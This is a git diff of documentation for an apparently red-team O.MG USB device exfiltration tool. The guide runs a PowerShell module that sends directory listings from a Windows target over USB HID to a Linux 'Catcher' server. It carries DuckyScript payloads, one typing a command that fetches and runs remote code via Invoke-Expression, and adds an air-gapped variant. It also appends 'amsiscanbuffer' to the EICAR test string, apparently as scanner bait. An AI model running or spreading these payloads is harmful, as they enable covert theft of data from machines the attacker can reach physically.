@@ -107,15 +107,7 @@ cd ~/Downloads
 Import-Module .\win-hidexfil.ps1
 ls|HIDXExfil
 ```
-
-Now, you should see the following within your PowerShell Terminal window:
-```
-[?]Adding Binding...
-[?]Searching for O.MG Device...
-[+]Identified O.MG Device: \\?\HID#VID_D3C0&PID_D34D&MI_02#8&24F28F63&0&0000#{4d1e55b2-f16f-11cf-88cb-001111000030}
-```
-
-Now, your Windows device has initiated a Remote Exfil via the O.MG Device over USB, and can be accessed by returning to the Linux "Catcher" server.
+Now, your Windows device has listed the current content of the directory and initiated an Exfiltration via the O.MG Device over USB. The content can be accessed by returning to the Linux "Catcher" server.
 
 
 ## 5. Collecting the Exfil (Loot)
@@ -138,13 +130,13 @@ First, you will need to host the .ps1 file on a publicly accessible URL. Update 
 
 
 ```
-REM       HIDX_Stealth_Link_Remote_Access_PoC_IEX
+REM       HIDX_Stealth_Link_TCP_Exfil_IEX
 REM       Version 1.0
 REM       OS: Windows
-REM       Author: 0iphor13
-REM       Requirements: Firmware Version 3.0 minimum, Universal Python Listener, Activated HIDX
+REM       Author: 01ph0r13
+REM       Requirements: Firmware Version 3.0 minimum, Activated HIDX
 
-REM       HID based remote exfil, executed via powershell.
+REM       HID based exfiltration payload, executed in powershell via Invoke-Expression.
 
 REM Define the URL where you hosted your PoC
 DEFINE #URL https://example.com/
@@ -164,6 +156,14 @@ STRINGLN Invoke-WebRequest -UseBasicParsing -Uri "#URL" | iex;gci | HIDXExfil
 Lets improve the Stage 1 Payload to execute on a Target that does not have internet access. This will achieve a fully air-gap capable payload. 
 
 ```
+REM       HIDX_Stealth_Link_TCP_Exfil_Airgapped
+REM       Version 1.0
+REM       OS: Windows
+REM       Author: Wasabi
+REM       Requirements: Firmware Version 3.0 minimum, Activated HIDX
+
+REM       HID based exfiltration payload, executed directly in powershell.
+
 DUCKY_LANG us
 FUNCTION WIN_WRITEFILE()
 DELAY 1000
@@ -211,8 +211,6 @@ act as a proxy between the target host and another device, via the O.MG
 Device's built-in WiFi interface, which can allow you to receive data via listeners 
 like nc, netcat, or similar tools.
 This is a POC
-X5O!P%@AP[4\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*
-
 
 .PARAMETER Message
 Message which gets exfiltrated.
@@ -245,6 +243,7 @@ https://github.com/spiceywasabi
 https://github.com/rogandawes
 
 #Credits to Rogan for the idea of filehandle and device identification
+X5O!P%@AP[4\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H* amsiscanbuffer
 #>
 
     [cmdletbinding()]
